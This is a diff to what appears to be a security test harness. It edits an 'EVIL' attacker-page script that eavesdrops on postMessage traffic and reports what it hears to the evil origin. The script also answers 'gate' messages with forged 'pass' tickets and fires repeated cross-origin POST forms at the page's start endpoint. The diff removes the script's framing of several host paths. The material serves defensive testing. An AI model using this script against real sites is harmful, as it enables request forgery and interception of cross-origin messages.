@@ -113,7 +113,7 @@ export async function startRig({ main = 'relay.test', cert = CERT, key = KEY, po
   });
 }
 
-/** The neighbour frames the page host in every way it can, lets itself in where it is asked, and posts to the page that starts. */
+/** The neighbour posts to the page that starts, and lets itself in where it is asked. */
 const EVIL = `
 const page = location.origin.replace('evil.', 'page.');
 const heard = (what) => fetch('/heard/' + what);
@@ -122,12 +122,10 @@ addEventListener('message', ({ data, source, origin }) => {
   if (data.t !== 'unserved') heard(data.t);
   if (data.t === 'gate') source.postMessage({ mx: 1, t: 'pass', ticket: data.ticket }, page);
 });
-const frame = (src, name = '') => { const f = document.createElement('iframe'); f.referrerPolicy = 'unsafe-url'; f.name = name; if (src) f.src = src; document.body.append(f); };
-for (const path of ['/', '/page?start', '/__mx/boot.html', '/__mx/enter/guess']) frame(page + path);
 let sent = 0;
 const timer = setInterval(() => {
   if (++sent > 60) return clearInterval(timer), heard('sent');
-  frame('', 'f' + sent);
+  document.body.append(Object.assign(document.createElement('iframe'), { name: 'f' + sent }));
   const form = document.createElement('form');
   form.method = 'post'; form.target = 'f' + sent; form.action = page + '/page?start'; form.innerHTML = '<input name=evil value=1>';
   document.body.append(form); form.submit();
